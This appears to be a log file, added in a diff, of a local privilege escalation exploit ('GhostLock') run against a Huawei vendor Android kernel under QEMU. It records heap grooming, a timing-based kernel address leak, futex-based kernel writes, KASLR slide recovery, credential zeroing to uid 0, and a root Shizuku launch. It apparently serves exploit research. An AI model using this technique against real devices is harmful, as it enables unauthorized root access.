+[    0.000000s][pid:1,cpu2,swapper/0,7][dfx_bootup_keypoint]:<bbox fail>value[97] is invalid
+[    0.000000s][pid:1,cpu2,swapper/0,8][DUBAI][I] dubai_proc_cputime_reset: Dubai cpu process stats reset
+[    0.000000s][pid:1,cpu2,swapper/0,9][DUBAI][E] dubai_cpu_configs_init: Invalid cpufreq policy or idle device: 0
+[    0.000000s][pid:1,cpu2,swapper/0,0][DUBAI][I] dubai_init: Succeed to init dubai module
+[    0.000000s][pid:1,cpu2,swapper/0,1]BCMDHD:dhd_module_init in
+[    0.000000s][pid:1,cpu2,swapper/0,2]Unable to find hw_connectivity, using default
+[    0.000000s][pid:1,cpu2,swapper/0,3][I/DSM] client dsm_wifi register success
+[    0.000000s][pid:1,cpu2,swapper/0,4]BCMDHD:no wifi platform data, skip
+[    0.000000s][pid:1,cpu2,swapper/0,5]WIFI_DBG dhd trace log: dhd_bus_register: Enter 
+[    0.000000s][pid:1,cpu2,swapper/0,6]BCMDHD:No Broadcom PCI device enumerated!
+[    0.000000s][pid:1,cpu2,swapper/0,7]BCMDHD:dhd_module_init: Failed to load the driver, try cnt 3
+[    0.000000s][pid:1,cpu2,swapper/0,8]BCMDHD:no wifi platform data, skip
+[    0.000000s][pid:1,cpu2,swapper/0,9]WIFI_DBG dhd trace log: dhd_bus_register: Enter 
+[    0.000000s][pid:1,cpu2,swapper/0,0]BCMDHD:No Broadcom PCI device enumerated!
+[    0.000000s][pid:1,cpu2,swapper/0,1]BCMDHD:dhd_module_init: Failed to load the driver, try cnt 2
+[    0.000000s][pid:1,cpu2,swapper/0,2]BCMDHD:no wifi platform data, skip
+[    0.000000s][pid:1,cpu2,swapper/0,3]WIFI_DBG dhd trace log: dhd_bus_register: Enter 
+[    0.000000s][pid:1,cpu2,swapper/0,4]BCMDHD:No Broadcom PCI device enumerated!
+[    0.000000s][pid:1,cpu2,swapper/0,5]BCMDHD:dhd_module_init: Failed to load the driver, try cnt 1
+[    0.000000s][pid:1,cpu2,swapper/0,6]BCMDHD:no wifi platform data, skip
+[    0.000000s][pid:1,cpu2,swapper/0,7]WIFI_DBG dhd trace log: dhd_bus_register: Enter 
+[    0.000000s][pid:1,cpu2,swapper/0,8]BCMDHD:No Broadcom PCI device enumerated!
+[    0.000000s][pid:1,cpu2,swapper/0,9]BCMDHD:dhd_module_init: Failed to load the driver, try cnt 0
+[    0.000000s][pid:1,cpu2,swapper/0,0]BCMDHD:dhd_module_init: Failed to load driver max retry reached**
+[    0.000000s][pid:1,cpu2,swapper/0,1]BCMDHD:dhd_module_init out
+[    0.000000s][pid:1,cpu2,swapper/0,2]BCMDHD:0---- dhd_module_init in, return = -1
+[    0.000000s][pid:1,cpu2,swapper/0,3]WIFI_DBG wifi dsm_client_notify success
+[    0.000000s][pid:1,cpu2,swapper/0,4]BCMDHD:1--- dhd_module_init in, return = -1
+[    0.000000s][pid:1,cpu2,swapper/0,5][I/hiview_hievent] hiview_hievent_create : 909030001
+[    0.000000s][pid:1,cpu2,swapper/0,6][E/sensorhub] is_sensorhub_disabled, can not find node  sensorhub_status n
+[    0.000000s][pid:1,cpu2,swapper/0,7][E/sensorhub] is_sensorhub_disabled, can not find node  sensorhub_status n
+[    0.000000s][pid:1,cpu2,swapper/0,8][E/sensorhub] is_sensorhub_disabled, can not find node  sensorhub_status n
+[    0.000000s][pid:1,cpu2,swapper/0,9][E/sensorhub] is_sensorhub_disabled, can not find node  sensorhub_status n
+[    0.000000s][pid:1,cpu2,swapper/0,0][E/sensorhub] is_sensorhub_disabled, can not find node  sensorhub_status n
+[    0.000000s][pid:1,cpu2,swapper/0,1][E/sensorhub] is_sensorhub_disabled, can not find node  sensorhub_status n
+[    0.000000s][pid:1,cpu2,swapper/0,2][E/sensorhub] is_sensorhub_disabled, can not find node  sensorhub_status n
+[    0.000000s][pid:1,cpu2,swapper/0,3][E/sensorhub] is_sensorhub_disabled, can not find node  sensorhub_status n
+[    0.000000s][pid:1,cpu2,swapper/0,4][E/sensorhub] is_sensorhub_disabled, can not find node  sensorhub_status n
+[    0.000000s][pid:1,cpu2,swapper/0,5][E/sensorhub] is_sensorhub_disabled, can not find node  sensorhub_status n
+[    0.000000s][pid:6,cpu6,kworker/u16:0,6][E/sensorhub] is_sensorhub_disabled, can not find node  sensorhub_status n
+[    0.000000s][pid:6,cpu6,kworker/u16:0,7][I/hiview_hievent] hiview_hievent_report : 909030001
+[    0.000000s][pid:6,cpu6,kworker/u16:0,8][I/DSM] dsm_wifi finish notify
+[    0.000000s][pid:1,cpu2,swapper/0,9][E/kbhub_channel] kbhub_init sensorhub disabled
+[    0.000000s][pid:1,cpu2,swapper/0,0][E/sensorhub] is_sensorhub_disabled, can not find node  sensorhub_status n
+[    0.000000s][pid:1,cpu2,swapper/0,1][I/power_ioctl] list init
+[    0.000000s][pid:1,cpu2,swapper/0,2]ALSA device list:
+[    0.000000s][pid:1,cpu2,swapper/0,3]  No soundcards found.
+[    0.000000s][pid:1,cpu2,swapper/0,4]uart-pl011 9000000.pl011: pl011_startup: ttyAMA0
+[    0.000000s][pid:1,cpu2,swapper/0,5]uart-pl011 9000000.pl011: no DMA platform data
+[    0.000000s][1970:01:01 00:00:02][pid:1,cpu5,swapper/0,6]Freeing unused kernel memory: 4032K
+[    0.000000s][pid:1,cpu5,swapper/0,7]Kernel init end, jump to execute/init
+
+[[qemu-init] PID 1 alive]
+[qemu-init] glmatch iter=0 scale=10 low=9272 high=9839 min=2269 managed=357781 free=348892
+[qemu-init] glmatch iter=1 scale=49 low=10458 high=12211 min=2269 managed=357781 free=348892
+[qemu-init] glmatch iter=2 scale=54 low=10637 high=12569 min=2269 managed=357781 free=348892
+[qemu-init] glmatch: wmem=8388608 rmem=8388608 min_free=9078 extra=27852 scale=54 low=10637 high=12569 managed=357781
+[qemu-init] glshape: free=116955 managed=357781 target=117000
+
+
+
+===== HMA-AL00 vendor kernel under QEMU =====
+Linux version 4.14.116 (fangqiyu@family-server) (gcc version 8.4.0 (Buildroot 2020.02-00011-g7ea8a52)) #13 SMP PREEMPT Wed Dec 9 09:03:44 CST 2026
+
+--- cmdline ---
+console=ttyAMA0 earlycon=pl011,0x9000000 panic=1 hhee_enable=false cma=0 glmatch=1 glshape=1 glargs=0xffffffc000000000,0xffffffc080000000 
+
+--- cpu count ---
+processor	: 0
+processor	: 1
+processor	: 2
+processor	: 3
+processor	: 4
+processor	: 5
+processor	: 6
+processor	: 7
+
+--- GhostLock prerequisites (from built-in config) ---
+[init] /proc/config.gz present=1
+
+--- hw_futex_pi_enabled ---
+1
+
+--- identity / creds ---
+  uid=0 euid=0 gid=0
+
+===== READY - entering exploit harness =====
+  exec /exploit argc=3 args: [/exploit] [0xffffffc000000000] [0xffffffc080000000]
+[gl] host-cpus: count=8 main_cpu=7
+[gl] RLIMIT_NICE cur=40 max=40
+[shizuku] resolve: apk=/dummy.apk (R_OK=0) bin=/starter (X_OK=0) log=/data/local/tmp/gl-shizuku.log (ok=1)
+[gl] syms: disabled (GL_NO_KALLSYMS: no /proc/kallsyms, no /syms.txt, no GL_SYMS_FILE; addresses = System.map + captured slide)
+[probe] uid=0 mm_struct size=896 objs/slab=36 slab_bytes=32768 slabs=-1
+[probe] dma-kmalloc-4k size=4096 objs/slab=8 pages/slab=8 slabs=-1
+[reclaim] r6-early: hh0=0 free=116842 cma=0 A=116842 floor=14625 batch=31 high=186 managed=357781
+[groom] burn: 720 mm(s) to consume the partial list
+[groom] groom cpu = 2 (inherited by every child)
+[groom] fixed geometry: 36 objects/slab (896-byte, order-3), boundary scan skipped
+[groom] align: dummies=32 slabs 22 -> 23 (d_o3=+1 d_o0=+0)
+[groom] align: dummies=64 slabs 23 -> 24 (d_o3=+1 d_o0=+0)
+[groom] align: OK dummies=96 slabs=25 (o3=25 o0=0) validation d_o3=+1
+[gl] live child: start rc=0 pid=1098 (burst, gated)
+[groom] burst: slabs 25 -> 27 (d_o3=+2 d_o0=+0) OK
+[ks] mm_struct cache stride=896 slab_bytes=32768 objects_per_slab=36
+[ks] uid=2000 ncpu=8 hashsize=2048 mask=0x7ff
+[ks] PILE=0x7f802d8000 ARENA=0x7f782d7000 pages=32769 span=128MB
+[ks] pile attempt 1: made=1024 latency=88704 (42.5x)
+[ks] A: made=1024 pile=88704 empty(before)=2088 (42.5x)
+[ks] A: scan nslow(>3132)=969
+[ks] A->B: tearing down
+[    0.000000s][1970:01:01 00:00:11][pid:1116,cpu5,in irq,8]hrtimer: interrupt took 57495648 ns
+[    0.000000s][pid:184,cpu2,kworker/2:1,9][I/smpl] monitor_work begin
+[ks] B: empty=2072 pile=88704 -> pile torn down
+[ks] B: measuring (fast ceiling 3108)
+[ks] B: fast-again candidates: 965 (of 969 slow)
+[ks] C: made2=1024 pile=82396 (39.5x)
+[ks] C: confirming ns3 > 8239 [10% of this pile's 82396]
+[ks] C: confirmed: 23
+[ks]   #0 addr=0x7f785e0848 ns1=369620 ns2=2080 ns3=370980
+[ks]   #1 addr=0x7f78623a60 ns1=366432 ns2=2076 ns3=370940
+[ks]   #2 addr=0x7f78c2aa98 ns1=366468 ns2=2060 ns3=369872
+[ks]   #3 addr=0x7f78cd2fd8 ns1=378344 ns2=2056 ns3=373760
+[ks]   #4 addr=0x7f79b67480 ns1=365772 ns2=2076 ns3=371568
+[ks]   #5 addr=0x7f79e5dc30 ns1=361324 ns2=2096 ns3=370548
+[ks]   #6 addr=0x7f7a4bcf28 ns1=370000 ns2=2096 ns3=374372
+[ks]   #7 addr=0x7f7a7ac6a8 ns1=359840 ns2=2088 ns3=370428
+[ks]   #8 addr=0x7f7aeccfa8 ns1=368216 ns2=2064 ns3=369440
+[ks]   #9 addr=0x7f7b4ed0b0 ns1=367516 ns2=2064 ns3=372592
+[ks]   #10 addr=0x7f7b7734e0 ns1=379696 ns2=2104 ns3=370112
+[ks]   #11 addr=0x7f7b7764f8 ns1=364732 ns2=2088 ns3=370124
+[ks]   #12 addr=0x7f7bdf58f0 ns1=361336 ns2=2096 ns3=370148
+[ks]   #13 addr=0x7f7be71cd0 ns1=367676 ns2=2104 ns3=370284
+[ks]   #14 addr=0x7f7c1dd830 ns1=373712 ns2=2080 ns3=370132
+[ks]   #15 addr=0x7f7c9151f0 ns1=369916 ns2=2096 ns3=371368
+[ks]   #16 addr=0x7f7d035af0 ns1=386684 ns2=2064 ns3=370472
+[ks]   #17 addr=0x7f7da5dc30 ns1=361708 ns2=2084 ns3=371764
+[ks]   #18 addr=0x7f7dd8b5a0 ns1=368136 ns2=2084 ns3=369812
+[ks]   #19 addr=0x7f7ea88d88 ns1=368488 ns2=2056 ns3=370192
+[ks]   #20 addr=0x7f7f472cd8 ns1=369392 ns2=2064 ns3=371376
+[ks]   #21 addr=0x7f7f739310 ns1=372056 ns2=2080 ns3=369648
+[ks]   #22 addr=0x7f80233ae0 ns1=389348 ns2=2080 ns3=370648
+[ks] searching 252 candidate linear bases (0xffffffc000000000..0xfffffffec0000000 step 0x40000000), span 2048MB each
+[ks] full match at base 0xffffffc500000000 after 21/252 bases
+[ks] best=23/23 mm=0xffffffc55bfb9c00
+[ks] model predicted_hit=0/0 (0%) predicted_miss=24/24 (100%) round 1
+[ks] model predicted_hit=0/0 (0%) predicted_miss=24/24 (100%) round 2
+[ks] model predicted_hit=0/0 (0%) predicted_miss=24/24 (100%) round 3
+[ks] model accepted: 23 constraints, prediction unavailable
+[ks] MM_LEAKED=0xffffffc55bfb9c00
+[groom] target child pid=1061 pre=35 mm_slabs=-1
+[leak] leaker pid=1061 still alive, holding its mm
+[leak] holding 20s at mm=0xffffffc55bfb9c00 for inspection
+[    0.000000s][1970:01:01 00:00:31][pid:191,cpu5,kworker/5:1,0]InitWatchdog: init_watchdog is not enabled
+[reclaim] leaker early pin: 1 of 1 thread(s) -> cpu 2
+[ks] mm_struct cache stride=896 slab_bytes=32768 objects_per_slab=36
+[ks] uid=2000 ncpu=8 hashsize=2048 mask=0x7ff
+[ks] PILE=0x7f802d8000 ARENA=0x7f782d7000 pages=32769 span=128MB
+[ks] pile attempt 1: made=1024 latency=81960 (39.3x)
+[ks] A: made=1024 pile=81960 empty(before)=2088 (39.3x)
+[ks] A: scan nslow(>3132)=1857
+[ks] A->B: tearing down
+[ks] B: empty=4640 pile=81960 -> pile torn down
+[ks] B: measuring (fast ceiling 6960)
+[ks] B: fast-again candidates: 1857 (of 1857 slow)
+[ks] C: made2=1024 pile=65848 (31.5x)
+[ks] C: confirming ns3 > 6584 [10% of this pile's 65848]
+[ks] C: confirmed: 18
+[ks]   #0 addr=0x7f78a5cc28 ns1=415684 ns2=2088 ns3=368256
+[ks]   #1 addr=0x7f78f111d0 ns1=381880 ns2=2048 ns3=376156
+[ks]   #2 addr=0x7f79d7a518 ns1=376136 ns2=2068 ns3=376668
+[ks]   #3 addr=0x7f7a39d630 ns1=383284 ns2=2076 ns3=377852
+[ks]   #4 addr=0x7f7a75e438 ns1=382312 ns2=2056 ns3=366224
+[ks]   #5 addr=0x7f7abe2858 ns1=378072 ns2=2064 ns3=365672
+[ks]   #6 addr=0x7f7b84ab98 ns1=382832 ns2=2092 ns3=367192
+[ks]   #7 addr=0x7f7b85fc40 ns1=373956 ns2=2080 ns3=377400
+[ks]   #8 addr=0x7f7b8d4fe8 ns1=374580 ns2=2100 ns3=377908
+[ks]   #9 addr=0x7f7cdc8788 ns1=376756 ns2=2064 ns3=377664
+[ks]   #10 addr=0x7f7cf724d8 ns1=377656 ns2=2072 ns3=368040
+[ks]   #11 addr=0x7f7d9563f8 ns1=379232 ns2=2084 ns3=367992
+[ks]   #12 addr=0x7f7d9ed8b0 ns1=376600 ns2=2084 ns3=361352
+[ks]   #13 addr=0x7f7dbee8b8 ns1=378128 ns2=2084 ns3=377744
+[ks]   #14 addr=0x7f7f7724d8 ns1=375820 ns2=2064 ns3=367636
+[ks]   #15 addr=0x7f7fc65c70 ns1=377080 ns2=3336 ns3=373472
+[ks]   #16 addr=0x7f7fd60448 ns1=380892 ns2=3068 ns3=378096
+[ks]   #17 addr=0x7f801d8808 ns1=375836 ns2=2076 ns3=364052
+[ks] searching 252 candidate linear bases (0xffffffc000000000..0xfffffffec0000000 step 0x40000000), span 2048MB each
+[    0.000000s][1970:01:01 00:01:02][pid:191,cpu5,kworker/5:1,1]InitWatchdog: init_watchdog is not enabled
+[ks] full match at base 0xffffffc500000000 after 21/252 bases
+[ks] best=18/18 mm=0xffffffc55b57de80
+[ks] model predicted_hit=0/0 (0%) predicted_miss=24/24 (100%) round 1
+[ks] model predicted_hit=0/0 (0%) predicted_miss=19/24 (79%) round 2
+[ks] model predicted_hit=0/0 (0%) predicted_miss=22/24 (91%) round 3
+[ks] model accepted: 18 constraints, prediction unavailable
+[ks] MM_LEAKED=0xffffffc55b57de80
+[gl] live child mm=0xffffffc55b57de80 pid=1098
+[reclaim] target 0xffffffc55bfb8000 is the upper half (bit15=1); upper half costs one extra order-3 allocation, not a rerun
+[leak] S=0xffffffc55bfb8000 slot=8/36 stride=896 full=0
+[leak] mm=0xffffffc55bfb9c00 target_page=0xffffffc55bfb8000 state=1
+[groom] post=36 mm_slabs=-1
+[groom] ballast: 1152 forked, all kept alive as full-slab push sources (want 1152)
+[reclaim] DIAG after ballast: total_objects=2124 slabs=59 partial=-1 objects_partial=-1 cpu_slabs=-1
+[groom] seeds=16 x 36 mm_slabs=-1
+[reclaim] seed fds still open: 576 of 576 (first fd=6)
+[reclaim] before free: total_objects=2700 slabs=75 partial=-1 objects_partial=-1 cpu_slabs=-1
+[reclaim] free phase pinned to cpu 2
+[reclaim] after seed/pre free: total_objects=2700 slabs=75 partial=-1 objects_partial=-1 cpu_slabs=-1
+[gl] gadget=0 fake_task=0
+[gl] r6 compact page S=0xffffffc55bfb8000 task=0xffffffc55bfb8000 pair10=0xffffffc55bfb8660
+[reclaim] borrows churned before the kill
+[reclaim] r6-guards: A memfd=649 pathfd=84 refs=70 ballast=16
+[    0.000000s][1970:01:01 00:01:33][pid:191,cpu5,kworker/5:1,2]InitWatchdog: init_watchdog is not enabled
+[reclaim] r6-prep: free=64477 cma=0 hh=0 A=64477 min=2269 low=10637 high=12569 managed=357781 hh0=0 max_hh_eff=5120 A_FLOOR=14625 C_des=18721 scratch=37442 A0=64477 A0_req=60259
+[reclaim] r6-prewarm: target=41516 N=51543 keep=6443 freed=45100 skbuff_free=45010
+[reclaim] r6-drain: sent=26400 A=19256 F4k=16 skbuff_free=18703 phase=1
+[reclaim] r6-drain: confirmed_empty=1 fallback_slabs=17 conf_pages=1 A_conf0=19297 A_final_min=19297 seeded=0 phase=2a
+[reclaim] r6-drain: confirmed_empty=1 fallback_slabs=18 conf_pages=1 A_conf0=19338 A_final_min=19338 seeded=8 phase=final
+[reclaim] r6-params: F_init=75028 F_after=64477 A_post=45651 pad=256 dummy=376 seed=8 reset_kills=13 reset_drop=28 D=16 per_sock_cap=3268 maxmsgs=31131 drain_msgs=26410 seed_dma_free=6 seed_f4k=17
+[reclaim] r6-post: mm=75/2700/2478->74/2664/2477 skbuff_delta=(0,0) dma4k_delta=(2,9) f4k_delta=1 tpl_groups=1 tpl_msgs=9 pcp0=158->pcp1=158 hh=0->0 A=19338 free=19338->19338 guard=ok
+[gl] spray done, entering GhostLock stage
+[gl] ashmem_misc/core_pattern lookup failed
+[gl] random_table lookup failed
+[gl] random_table=0 bootid_slot=0x148
+[gl] ashmem_misc=0 core_pattern=0
+[gl] helper staged: ok
+[gl] hwlog fd=85 errno=2
+[gl] now uid=2000 euid=2000
+[gl] boot_id(before) = d93a42dd-771e-4c03-937c-6c26359bb655
+[probe] opened /proc/1098/stat
+[probe] stat(1098) bytes=172 tail: 1098 (exploit) S 208 0 0 0 -1 1077936448 37023 0 0 0 5665 639 0 0 20 0 1 0 852 35446784 339 18446744073709551615 1 1 0 0 0 0 20483 0 0 0 0 0 17 6 0 0 0 0 0 0 0 0 0 0 0 0 0
+
+[probe] mm_b=0xffffffc55b57de80 S=0xffffffc55bfb8000 start_stack(before)=0x21ce000
+[gl] W LOCK_PI(inner)=0 e=0
+[gl] O LOCK_PI(target)=0 e=0
+[gl] waiter-armed: tid=8539 main_cpu=2 waiter_cpu=7 park_cpu=6 state=S policy=0->3 nice=-20 nv=4 vol=1 guard=ok
+[gl] sched_setattr(tid 8539, policy 0->3 nice -20)=0 errno=0 carrier_rc=0 carrier_errno=0 waiter_guard=nv=4->4 vol=1->1 guard=ok
+[gl] carrier landed on tid 8539; walk completed
+[gl] W sink-lock(target)=-1 e=35
+[probe] write rc=0
+[capture] r6 stream: mode=dgram_tpl msgs=9 scan_idx=7 len=3776 peek=3776 valid=1 slide=0x824600000 2MB_aligned=1
+[probe] vsize(after)=0xfffc55bfb8000000 expect=0xfffc55bfb8000000  WRITE-LANDED
+[gl] SLIDE-CHAIN slide=0x824600000 => random_table=0xffffff882ec6e670 init_cred=0xffffff882ea030c0 empty_zero_page=0xffffff882ee04000 hkip_uid=0xffffff882f00c000 hkip_gid=0xffffff882f00b000
+[gl] SYMBOL-SOURCE: none (GL_NO_KALLSYMS build; all addresses above = link-time System.map value + captured slide)
+[ks] live-child harden: prctl=0(errno=0) setsid=1098(errno=0) sigmask=0(errno=0) -> OK
+[gl] live child hardened (PDEATHSIG=0, setsid, signals blocked) before write1
+[gl] W LOCK_PI(inner)=0 e=0
+[gl] O LOCK_PI(target)=0 e=0
+[gl] waiter-armed: tid=8541 main_cpu=2 waiter_cpu=7 park_cpu=6 state=S policy=0->3 nice=-20 nv=2 vol=1 guard=ok
+[gl] sched_setattr(tid 8541, policy 0->3 nice -20)=0 errno=0 carrier_rc=0 carrier_errno=0 waiter_guard=nv=2->2 vol=1->1 guard=ok
+[gl] carrier landed on tid 8541; walk completed
+[gl] W sink-lock(target)=-1 e=35
+[gl] write1 (read mm->owner) rc=0
+[gl] boot_id after write1: 805e675b-c5ff-ffff-b8e7-c62e88ffffff
+[gl] mm->owner = 0xffffffc55b675e80
+[gl] W LOCK_PI(inner)=0 e=0
+[gl] O LOCK_PI(target)=0 e=0
+[gl] waiter-armed: tid=8543 main_cpu=2 waiter_cpu=7 park_cpu=6 state=S policy=0->3 nice=-20 nv=1 vol=1 guard=ok
+[gl] sched_setattr(tid 8543, policy 0->3 nice -20)=0 errno=0 carrier_rc=0 carrier_errno=0 waiter_guard=nv=1->1 vol=1->1 guard=ok
+[gl] carrier landed on tid 8543; walk completed
+[gl] W sink-lock(target)=-1 e=35
+[gl] HKIP-PID0-COLLAT oracle rc=0 BEFORE=4a040000-4a04-0000-b8e7-c62e88ffffff
+ want_prefix=4a040000
+[gl] W LOCK_PI(inner)=0 e=0
+[gl] O LOCK_PI(target)=0 e=0
+[gl] waiter-armed: tid=8545 main_cpu=2 waiter_cpu=7 park_cpu=6 state=S policy=0->3 nice=-20 nv=2 vol=1 guard=ok
+[gl] sched_setattr(tid 8545, policy 0->3 nice -20)=0 errno=0 carrier_rc=0 carrier_errno=0 waiter_guard=nv=2->2 vol=1->1 guard=ok
+[gl] carrier landed on tid 8545; walk completed
+[gl] W sink-lock(target)=-1 e=35
+[gl] HKIP-PID0-COLLAT zero8 rc=0 AFTER=00000000-0000-0000-b8e7-c62e88ffffff
+ (want 00000000...)
+[gl] HKIP-PID0-VERIFY: pid bytes 00000000 rc=0 -> PASS
+[gl] W LOCK_PI(inner)=0 e=0
+[gl] O LOCK_PI(target)=0 e=0
+[gl] waiter-armed: tid=8547 main_cpu=2 waiter_cpu=7 park_cpu=6 state=S policy=0->3 nice=-20 nv=1 vol=1 guard=ok
+[gl] sched_setattr(tid 8547, policy 0->3 nice -20)=0 errno=0 carrier_rc=0 carrier_errno=0 waiter_guard=nv=1->1 vol=1->1 guard=ok
+[gl] carrier landed on tid 8547; walk completed
+[gl] W sink-lock(target)=-1 e=35
+[route-a] oracle task->cred rc=0 boot_id=c0008552-c5ff-ffff-b8e7-c62e88ffffff cred=0xffffffc5528500c0
+[gl] W LOCK_PI(inner)=0 e=0
+[gl] O LOCK_PI(target)=0 e=0
+[gl] waiter-armed: tid=8549 main_cpu=2 waiter_cpu=7 park_cpu=6 state=S policy=0->3 nice=-20 nv=1 vol=1 guard=ok
+[gl] sched_setattr(tid 8549, policy 0->3 nice -20)=0 errno=0 carrier_rc=0 carrier_errno=0 waiter_guard=nv=1->1 vol=1->1 guard=ok
+[gl] carrier landed on tid 8549; walk completed
+[gl] W sink-lock(target)=-1 e=35
+[gl] W LOCK_PI(inner)=0 e=0
+[gl] O LOCK_PI(target)=0 e=0
+[gl] waiter-armed: tid=8551 main_cpu=2 waiter_cpu=7 park_cpu=6 state=S policy=0->3 nice=-20 nv=1 vol=1 guard=ok
+[gl] sched_setattr(tid 8551, policy 0->3 nice -20)=0 errno=0 carrier_rc=0 carrier_errno=0 waiter_guard=nv=1->1 vol=1->1 guard=ok
+[gl] carrier landed on tid 8551; walk completed
+[gl] W LOCK_PI(inner)=0 e=0
+[gl] W sink-lock(target)=-1 e=35
+[gl] O LOCK_PI(target)=0 e=0
+[gl] waiter-armed: tid=8553 main_cpu=2 waiter_cpu=7 park_cpu=6 state=S policy=0->3 nice=-20 nv=2 vol=1 guard=ok
+[gl] sched_setattr(tid 8553, policy 0->3 nice -20)=0 errno=0 carrier_rc=0 carrier_errno=0 waiter_guard=nv=2->2 vol=1->1 guard=ok
+[gl] carrier landed on tid 8553; walk completed
+[gl] W sink-lock(target)=-1 e=35
+[route-a] cred zero8 uid+gid=0 sgid+euid=0 egid+fsuid=0 (cred=0xffffffc5528500c0)
+[gl] RESULT: uid=2000 euid=2000 (route A: B cred zeroed, SID kept)
+[proof] hkip-gate open(/proc/self/stat)=4 errno=0 getuid=0 euid=0
+[proof] self-stat Pid=1098 (¸çÆ.ˆÿÿÿ0) R 208 1098 1098 0 -1 4194624 37023 0 0 0 5672 648 0 0 20 0 1 0 852 18445712455716831232 339 18446744073709551615 4194304 MARK_UID0 uid=0 euid=0 pid=1098
+ €­û   sQ     zQ     [Q     [Q     [Q     [Q     [Q     zQ                                             ÈxG     àžâÙ MARK_UID0 uid=0 euid=0 pid=1098
+[proof] open /tmp/proof-uid0.txt -> 4 errno=0
+[proof] wrote path#0 (uid=0)
+[shizuku] B: spawning starter bin=/starter apk=/dummy.apk log=/data/local/tmp/gl-shizuku.log
+[shizuku] B: cloned child pid=8555
+info: inherited fd1=/data/local/tmp/gl-shizuku.log
+info: use apk path from argv
+info: apk path is /dummy.apk
+info: starter begin
+info: uid=0 euid=0 gid=0 egid=0 pid=8555
+info: getresuid=0,0,0
+info: getresgid=0,0,0
+info: Uid:	0	0	0	0
+info: Gid:	0	0	0	0
+info: Groups:	 
+info: CapInh:	0000000000000000
+info: CapPrm:	0000007fffffffff
+info: CapEff:	0000007fffffffff
+info: CapBnd:	0000007fffffffff
+info: CapAmb:	0000000000000000
+info: NoNewPrivs:	0
+info: Seccomp:	0
+info: SigBlk:	0000000000000000
+info: SigIgn:	0000000000000000
+info: SigCgt:	0000000000000000
+info: hkip-open /exploit -> 3 errno=0
+info: hkip-open /proc/self/stat -> 3 errno=0
+info: starting server...
+info: shizuku_server pid is 8556
+info: shizuku_starter exit with 0
+SERVER: pid=8556 ppid=8555 uid=0 euid=0 gid=0 egid=0
+SERVER: getresuid=0,0,0
+SERVER: getresgid=0,0,0
+SERVER: Uid:	0	0	0	0
+SERVER: Gid:	0	0	0	0
+SERVER: CapInh:	0000000000000000
+SERVER: CapPrm:	0000007fffffffff
+SERVER: CapEff:	0000007fffffffff
+SERVER: CapBnd:	0000007fffffffff
+SERVER: SigBlk:	0000000000000000
+SERVER: SigCgt:	0000000000000000
+SERVER: hkip-open /init -> 3 errno=0
+SERVER: hkip-open /proc/self/stat -> 3 errno=0
+SERVER: alive after HKIP checks
+[gl] B_PROOF_MARKER stage=1 uid=0 euid=0 gate_fd=4 gate_errno=0 (parent shell-SID view)
+[gl] PROOF: MARK_UID0 uid=0 euid=0 pid=1098
+[gl] child status: Uid:	0	0	2000	0
+[gl] child status: Gid:	0	0	0	2000
+[gl] child status: CapInh:	0000000000000000
+[gl] child status: CapPrm:	0000000000000000
+[gl] child status: CapEff:	0000000000000000
+[gl] child status: CapBnd:	0000007fffffffff
+[gl] W LOCK_PI(inner)=0 e=0
+[gl] O LOCK_PI(target)=0 e=0
+[shizuku] B: starter reaped status=0 exited=1 code=0 signaled=0 sig=0 stage=2 exec_errno=0
+[gl] waiter-armed: tid=8557 main_cpu=2 waiter_cpu=7 park_cpu=6 state=S policy=0->3 nice=-20 nv=1 vol=1 guard=ok
+[gl] sched_setattr(tid 8557, policy 0->3 nice -20)=0 errno=0 carrier_rc=0 carrier_errno=0 waiter_guard=nv=1->1 vol=1->1 guard=ok
+[gl] carrier landed on tid 8557; walk completed
+[gl] W sink-lock(target)=-1 e=35
+[gl] CLEANUP(bootid-restore): boot_id data -> 0xffffffc55bfb8700 rc=0; parking for ever (no second attempt in this boot)
+qemu-system-aarch64: terminating on signal 15 from pid 265945 (bash)
